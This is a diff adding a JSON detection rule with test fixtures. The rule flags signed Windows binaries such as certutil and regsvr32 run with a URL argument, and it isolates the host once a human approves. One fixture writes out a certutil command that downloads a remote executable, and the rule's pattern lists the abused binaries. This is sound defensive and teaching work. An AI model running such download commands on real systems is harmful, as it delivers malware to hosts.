@@ -1,0 +1,51 @@
+{
+  "id": "lolbin-download-execute",
+  "title": "Signed system binary used to fetch or run remote code",
+  "category": "endpoint",
+  "summary": "An EDR process event shows a built-in Windows binary (certutil, mshta, regsvr32, rundll32) launched with a URL or script argument. Attackers use these to run code without dropping an obvious executable; a high case opens and a human approves isolating the host.",
+  "tags": ["edr", "lolbin", "execution", "approval"],
+  "attack": ["T1218"],
+  "secrets": ["EDR_ADMIN_URL"],
+  "egress_hosts": [],
+  "lab": [
+    "Send the 'certutil downloads' fixture: a high case, then an approval.",
+    "Approve: one call isolates the host.",
+    "Send the 'regsvr32 local dll' fixture: a local path argument is logged only.",
+    "Ask: why is the binary being signed not a defence? (Its signature is exactly what makes the abuse quiet.)"
+  ],
+  "workflow": {
+    "id": "lolbin-download-execute",
+    "name": "Signed system binary used to fetch or run remote code",
+    "trigger": { "hook": "$HOOK", "when": "exists(event.body.image) && exists(event.body.command_line)" },
+    "steps": [
+      { "id": "flag", "type": "set", "vars": { "abuse": "{{ (lower(event.body.image) == 'certutil.exe' || lower(event.body.image) == 'mshta.exe' || lower(event.body.image) == 'regsvr32.exe' || lower(event.body.image) == 'rundll32.exe') && lower(event.body.command_line) contains 'http' }}" } },
+      { "id": "kase", "type": "case", "when": "vars.abuse", "title": "{{ event.body.image }} reached out from {{ event.body.host }}", "severity": "high", "tags": ["endpoint", "execution"] },
+      { "id": "approve", "type": "approval", "when": "vars.abuse", "message": "Isolate {{ event.body.host }}? {{ event.body.image }} ran with a remote argument, parent {{ event.body.parent }}." },
+      { "id": "isolate", "type": "http", "when": "vars.abuse", "method": "POST", "url": "{{ secrets.EDR_ADMIN_URL }}/hosts/{{ urlencode(event.body.host) }}/isolate" },
+      { "id": "note", "type": "log", "when": "!vars.abuse", "message": "{{ event.body.image }} on {{ event.body.host }} has no remote argument." }
+    ]
+  },
+  "fixtures": [
+    {
+      "name": "certutil downloads",
+      "event": { "image": "certutil.exe", "command_line": "certutil -urlcache -f http://198.51.100.9/a.exe a.exe", "host": "ws-301", "parent": "winword.exe" },
+      "decisions": ["approved"],
+      "expect": {
+        "status": "succeeded",
+        "steps": { "flag": "succeeded", "kase": "succeeded", "approve": "succeeded", "isolate": "succeeded", "note": "skipped" },
+        "http": ["POST edr-admin-url.example.test/hosts/ws-301/isolate"],
+        "cases": [{ "severity": "high" }]
+      }
+    },
+    {
+      "name": "regsvr32 local dll",
+      "event": { "image": "regsvr32.exe", "command_line": "regsvr32 /s C:\\Program Files\\App\\x.dll", "host": "ws-302", "parent": "msiexec.exe" },
+      "expect": {
+        "status": "succeeded",
+        "steps": { "flag": "succeeded", "kase": "skipped", "approve": "skipped", "isolate": "skipped", "note": "succeeded" },
+        "http": [],
+        "cases": []
+      }
+    }
+  ]
+}
